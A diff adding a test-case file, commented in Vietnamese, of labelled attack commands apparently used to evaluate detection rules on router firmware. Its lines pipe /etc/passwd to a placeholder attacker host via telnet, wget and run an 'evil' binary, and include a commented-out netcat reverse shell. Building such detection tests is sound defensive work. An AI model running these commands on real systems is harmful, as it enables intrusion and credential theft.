@@ -1,0 +1,20 @@
+# Tập tình huống TẤN CÔNG (nhãn dương) cho mục 4.3.2. Mỗi dòng: 5 cột cách nhau bằng TAB.
+#   id   nhóm   luật_dự_kiến(dấu phẩy, "-" = ngoài phạm vi)   kiểm_mục_tiêu   lệnh_chèn_vào_system()
+# kiểm_mục_tiêu: data = máy nghe nhận dữ liệu; shell = máy nghe nhận kết nối ngược và lệnh echo
+# chạy được; file:/đường/dẫn = tệp tồn tại trong rootfs firmware sau ca; none = không kiểm.
+# Biến thay thế: {ATK} IP máy tấn công, {LPORT} cổng nghe, {HPORT} cổng máy phục vụ tệp.
+# Tên tệp tạm bắt đầu bằng kise_ để script dọn và killall sau mỗi ca. Dòng bắt đầu bằng # bị bỏ qua;
+# thêm # trước ca nào firmware không hỗ trợ (vd. nc không có -e).
+A01	exfil	4201,4202	data	cat /etc/passwd | telnet {ATK} {LPORT}
+A02	exfil	4201,4202	data	ls -la / | telnet {ATK} {LPORT}
+A03	dl-exec	4201,4003	shell	wget http://{ATK}:{HPORT}/evil -O /tmp/kise_a && chmod 777 /tmp/kise_a && /tmp/kise_a &
+A04	dl-exec	4201,4003	shell	wget http://{ATK}:{HPORT}/evil -O /var/kise_b && chmod 777 /var/kise_b && /var/kise_b &
+A05	dl-rename	4201,4003	shell	wget http://{ATK}:{HPORT}/evil -O /tmp/kise_c && mv /tmp/kise_c /tmp/kise_d && chmod 777 /tmp/kise_d && /tmp/kise_d &
+A06	dl-copy	4201,4003	shell	wget http://{ATK}:{HPORT}/evil -O /tmp/kise_e && cp /tmp/kise_e /tmp/kise_f && chmod 777 /tmp/kise_f && /tmp/kise_f &
+A07	dl-link	4201,4003	shell	wget http://{ATK}:{HPORT}/evil -O /tmp/kise_g && ln /tmp/kise_g /tmp/kise_h && chmod 777 /tmp/kise_h && /tmp/kise_h &
+A08	script	4201,4202	data	echo 'cat /etc/passwd | telnet {ATK} {LPORT}' > /tmp/kise_s.sh && sh /tmp/kise_s.sh
+# A09 bỏ qua: firmware AC15 không có nc (không PATH, không /bin/nc, busybox không có applet nc)
+# -> ca không khả thi và không có exec để bắt. Bật lại nếu firmware có nc hỗ trợ -e.
+#A09	revshell	4201,4202	shell	nc {ATK} {LPORT} -e /bin/sh
+A10	builtin	-	file:/tmp/kise_marker	echo kis > /tmp/kise_marker
+A11	builtin	-	file:/tmp/kise_leak	read l < /etc/passwd; echo $l > /tmp/kise_leak
